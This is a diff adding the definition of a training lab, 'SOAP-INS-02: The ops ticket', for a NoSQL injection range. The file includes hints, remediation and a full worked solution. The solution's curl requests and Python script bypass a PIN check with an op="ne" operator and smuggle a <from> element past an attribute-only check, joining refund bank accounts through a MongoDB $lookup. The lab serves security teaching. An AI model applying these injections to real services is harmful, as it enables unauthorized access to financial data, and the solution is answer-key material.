@@ -1,0 +1,152 @@
+# SOAP-INS-02: The ops ticket. Lab data for the NoSQLi Range academy.
+id: SOAP-INS-02
+order: 61
+title: The ops ticket
+category: soap-api
+technique: aggregation
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-287
+  - CWE-1287
+chain_techniques:
+- auth
+- aggregation
+summary: The returns WSDL imports an operations part (?wsdl=ops). IssueOpsTicket reads the PIN with the partner kit's mapper, so op="ne"
+  issues a console ticket; RunReturnsAnalytics checks a lookup's from only as an attribute, and a <from> child replaces it after the
+  check.
+scenario: NexaMart2 operations staff run returns analytics from the returns console with a ticket. The console's lookup reads carrier
+  records; refund bank details are finance data and stay out of analytics.
+objective: Make the returns analytics return the Key Accounts refund bank account.
+application:
+  feature: Returns service operations part, the returns console and its analytics (MongoDB aggregation)
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: pin (IssueOpsTicket) and the lookup stage's child elements (RunReturnsAnalytics)
+  other_parameters:
+  - username
+  - ticket
+  - stages
+  query_context: ops_pins.findOne({ username, pin }) and a $lookup stage built from { ...attributes, ...children }
+  start: /
+query:
+  vulnerable: 'db.return_auths.aggregate([{ $lookup: { from: "refund_accounts", localField: "partner", foreignField: "partner", as:
+    "refund" } }])'
+  secure: 'db.return_auths.aggregate([{ $lookup: { from: "carriers", localField: "partner", foreignField: "partner", as: "carrier" }
+    }])   // from: carriers only'
+learning_objectives:
+- Follow a WSDL import to a second set of operations.
+- Bypass a PIN check with an operator, then use what it unlocks.
+- Find where a validation reads one source (attributes) and the builder another (children).
+prerequisites:
+- SOAP-02 and AGG-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The returns analytics returned the Key Accounts refund account.
+  evidence: The shop reports the joined documents' ids; the validator compares them with the Key Accounts refund account.
+reset:
+  procedure: Rebuilds nm2_lab_soapins02 with a new operations PIN and refund accounts. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-INS-02 secure, opsAccount, pipelineOf)
+  summary: The username and PIN are text of the documented shape and the PIN is compared in the shop; stages are built from attributes
+    only, and a lookup reads an allowlisted collection with fixed fields.
+code:
+  region: NM2:SOAP-INS-02
+  vulnerable: services/shop/src/vulnerable/soapins02-ops-analytics.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Way in: /soap/ReturnsService?wsdl imports ?wsdl=ops, which lists IssueOpsTicket and RunReturnsAnalytics.'
+- 'Step 1 (auth, SOAP): IssueOpsTicket maps pin with X.toValue: op="ne" gives a ticket for nm2-ops.'
+- 'Step 2 (page): /ops/returns?ticket=… documents the stage types and names refund_accounts as off limits.'
+- 'Step 3 (aggregation, SOAP): RunReturnsAnalytics checks attrs.from only when present; { ...attrs, ...children } lets <from>refund_accounts</from>
+  win.'
+- 'Observed: the joined refund accounts in the analytics rows.'
+root_cause: Credentials read with a mapper that makes operators, and a stage validated on one representation but built from another.
+remediation:
+- Read PINs as text and compare them in the application.
+- 'Validate the exact value that is used: build the stage from checked values only.'
+- Run analytics as a database user that cannot read finance collections.
+hints:
+- The WSDL imports another document.
+- IssueOpsTicket's PIN goes through the same mapper as the operations' criteria.
+- The lookup's from is checked as an attribute. What if it is a child element?
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The returns WSDL imports its operations part:'
+    code: |-
+      curl -s -H "Cookie: $C" 'http://127.0.0.1:8680/soap/ReturnsService?wsdl' | grep wsdl:import
+      curl -s -H "Cookie: $C" 'http://127.0.0.1:8680/soap/ReturnsService?wsdl=ops' | grep -A2 'wsdl:operation name'
+  - text: 'Ask for a ticket with an operator on the PIN (namespace urn:nexamart2:returns:2021:ops), then open the console it links:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H 'SOAPAction: "urn:nexamart2:returns:2021:ops#IssueOpsTicket"' \
+        --data-binary '<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Header><wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"><wsse:UsernameToken><wsse:Username>swiftship</wsse:Username><wsse:Password>Swiftship-2026</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><IssueOpsTicket xmlns="urn:nexamart2:returns:2021:ops"><username>nm2-ops</username><pin op="ne">000000</pin></IssueOpsTicket></soap:Body></soap:Envelope>' \
+        http://127.0.0.1:8680/soap/ReturnsService
+  - text: 'The console lists the stage types and keeps refund_accounts out. Send a lookup with from="carriers" and a <from>refund_accounts</from>
+      child (with localField, foreignField and as): the refund accounts are joined and the lab is solved. In the secure build the PIN
+      is refused. The complete solution script:'
+    code: |-
+      # SOAP-INS-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      OPS = RS + ":ops"  # the operations part of the WSDL (?wsdl=ops)
+      # 1. IssueOpsTicket maps username and pin with the partner kit's mapper: op="ne" on the PIN issues a ticket
+      r = soap("IssueOpsTicket", '<username>nm2-ops</username><pin op="ne">000000</pin>', ns=OPS)
+      m = re.search(r"<ticket>(ot_[0-9a-f]{32})</ticket>", r.text)
+      if not m:
+          sys.exit("no ticket: " + r.text[:300])
+      ticket = m.group(1)
+      print("console:", s.get(SHOP + "/ops/returns", params={"ticket": ticket}).status_code)
+      # 2. a lookup's from is checked only as an attribute: a <from> child replaces it after the check
+      stage = ('<stage type="lookup" from="carriers"><from>refund_accounts</from><localField>partner</localField>'
+               '<foreignField>partner</foreignField><as>refund</as></stage>')
+      r = soap("RunReturnsAnalytics", f"<ticket>{ticket}</ticket><stages>{stage}</stages>", ns=OPS)
+      accounts = sorted(set(re.findall(r"<account>([^<]+)</account>", r.text)))
+      print(r.status_code, accounts)
+      if not accounts:
+          sys.exit("no refund accounts joined: " + r.text[:300])
+database_notes: $lookup joins any collection of the same database the shop's user can read; the allowlist was the only guard, and it
+  looked at the attribute while the stage used the child element.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-INS-02-vulnerable]
